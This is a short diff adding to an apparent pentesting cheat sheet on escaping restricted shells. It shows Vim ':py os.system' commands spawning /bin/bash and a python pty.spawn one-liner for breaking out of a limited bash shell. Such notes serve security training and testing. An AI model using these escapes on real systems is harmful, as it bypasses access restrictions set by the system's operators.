@@ -11,3 +11,6 @@
 Or
 * `:py import os`
 * `:py os.system("/bin/bash")`
+
+## If in limited bash shell
+* `python -c "import pty; pty.spawn('/bin/bash')"`
